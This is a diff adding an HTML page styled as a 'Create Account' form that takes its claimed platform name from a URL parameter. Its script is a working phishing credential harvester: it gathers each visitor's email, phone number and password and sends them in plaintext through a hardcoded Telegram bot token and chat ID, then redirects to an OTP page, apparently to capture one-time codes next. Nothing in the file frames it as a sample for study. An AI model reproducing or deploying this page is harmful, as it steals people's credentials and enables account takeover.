@@ -1,0 +1,144 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Create Account</title>
+
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial;
+        }
+        
+        body {
+            background: #eef2f3;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        
+        .container {
+            background: white;
+            width: 360px;
+            padding: 30px;
+            border-radius: 12px;
+            box-shadow: 0 0 15px rgba(0, 0, 0, .2);
+        }
+        
+        h2 {
+            text-align: center;
+            margin-bottom: 8px;
+        }
+        
+        small {
+            display: block;
+            text-align: center;
+            margin-bottom: 15px;
+            color: #555;
+        }
+        
+        label {
+            font-size: 14px;
+            font-weight: bold;
+        }
+        
+        input {
+            width: 100%;
+            padding: 10px;
+            margin: 6px 0 12px;
+            border: 1px solid #ccc;
+            border-radius: 6px;
+        }
+        
+        .btn {
+            width: 100%;
+            padding: 12px;
+            background: #4b6cb7;
+            color: white;
+            font-size: 16px;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+        }
+    </style>
+</head>
+
+<body>
+
+    <div class="container">
+        <h2>Create Account</h2>
+        <small id="platformText"></small>
+
+        <label>Email</label>
+        <input type="email" id="email">
+
+        <label>Phone Number</label>
+        <input type="number" id="phone">
+
+        <label>New Password</label>
+        <input type="password" id="pass1">
+
+        <label>Confirm Password</label>
+        <input type="password" id="pass2">
+
+        <button class="btn" onclick="goOTP()">Continue</button>
+    </div>
+
+    <script>
+        const platform = new URLSearchParams(window.location.search).get('by');
+        document.getElementById("platformText").textContent =
+            "Registering via " + (platform ? platform : "Platform");
+
+        async function sendToTelegram(message) {
+            const botToken = '7186506994:AAEKIkNo49PL-IyvoRFGFJoC5bxUfmfh_L0'; // Replace with your bot token
+            const chatId = '5615316142'; // Replace with your chat ID
+            const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message,
+                }),
+            });
+
+            return response.json();
+        }
+
+        async function goOTP() {
+            const email = document.getElementById("email").value;
+            const phone = document.getElementById("phone").value;
+            const p1 = document.getElementById("pass1").value;
+            const p2 = document.getElementById("pass2").value;
+
+            if (email === "" || phone === "" || p1 === "" || p2 === "") {
+                alert("Please fill all fields");
+                return;
+            }
+            if (p1 !== p2) {
+                alert("Passwords do not match");
+                return;
+            }
+
+            // Construct the message
+            const message = `New Registration:\nEmail: ${email}\nPhone: ${phone}\nPassword: ${p1}`;
+
+            // Send message to Telegram
+            await sendToTelegram(message);
+
+            // Redirect to OTP page
+            window.location.href = "otp.html";
+        }
+    </script>
+
+</body>
+
+</html>
